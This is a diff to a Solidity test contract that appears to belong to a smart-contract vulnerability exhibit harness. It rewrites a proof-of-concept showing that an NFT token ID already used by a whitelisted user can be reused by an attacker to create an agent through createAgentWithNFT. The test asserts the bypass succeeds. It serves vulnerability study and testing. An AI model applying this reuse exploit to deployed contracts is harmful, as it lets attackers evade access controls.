@@ -5,61 +5,50 @@ import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_201_L09_r1 is ExhibitHarness {
-    MockERC721 private nft;
+    MockERC721 internal nft;
+    address internal constant WL = address(0xBEEF);
+    address internal constant ATTACKER = address(0xCAFE);
+    uint256 internal constant TOKEN_ID = 1;
+    bytes32 internal constant WL_PROJECT = keccak256("wlProject");
+    bytes32 internal constant ATK_PROJECT = keccak256("atkProject");
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_admin_action", 1);
-
-        address whitelisted = address(0xB0B);
-        address attacker = address(0xA77AC4);
-        uint256 tokenId1 = 1;
-        uint256 tokenId2 = 2;
+        _victim(WL);
+        _attacker(ATTACKER);
 
         nft = new MockERC721();
         blueprint.setNFTContractAddress(address(nft));
+        blueprint.addWhitelistAddress(WL);
+        nft.mint(WL, TOKEN_ID);
 
-        _createWhitelistedAgent(whitelisted, tokenId1);
+        vm.prank(WL);
+        blueprint.createAgentWithWhitelistUsers(
+            WL_PROJECT,
+            "proposal",
+            address(0),
+            "https://app.crestal.network",
+            TOKEN_ID
+        );
 
-        // Owner resets the whitelisted user's creation status and token status.
-        blueprint.resetAgentCreationStatus(whitelisted, tokenId1);
+        // Simulate the NFT being transferred to the attacker after consumption.
+        nft.mint(ATTACKER, TOKEN_ID);
 
-        // Attacker is not whitelisted but owns an NFT.
-        nft.mint(attacker, tokenId2);
-        assertFalse(blueprint.isWhitelistUser(attacker), "attacker should not be whitelisted");
-
-        bytes32 attackerProjectId = keccak256("attacker-project");
         bytes memory data = abi.encodeWithSelector(
             blueprint.createAgentWithNFT.selector,
-            attackerProjectId,
-            "base64Proposal",
+            ATK_PROJECT,
+            "proposal2",
             address(0),
-            "serverURL",
-            tokenId2
+            "https://app.crestal.network",
+            TOKEN_ID
         );
 
-        vm.startPrank(attacker);
-        bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
-        vm.stopPrank();
-
-        assertTrue(ok, "bypass failed");
+        vm.prank(ATTACKER);
+        bool ok = _bypass("tokenIdReuseAcrossWhitelistAndNFT", address(blueprint), data);
+        assertTrue(ok, "tokenId reuse blocked");
         assertTrue(
-            blueprint.getLatestDeploymentRequestID(attacker) != bytes32(0),
-            "attacker agent was not created"
-        );
-    }
-
-    function _createWhitelistedAgent(address whitelisted, uint256 tokenId) private {
-        blueprint.addWhitelistAddress(whitelisted);
-        nft.mint(whitelisted, tokenId);
-
-        vm.prank(whitelisted);
-        blueprint.createAgentWithWhitelistUsers(
-            projectId,
-            "base64Proposal",
-            address(0),
-            "serverURL",
-            tokenId
+            blueprint.getLatestDeploymentRequestID(ATTACKER) != bytes32(0),
+            "no agent created for attacker"
         );
     }
 }
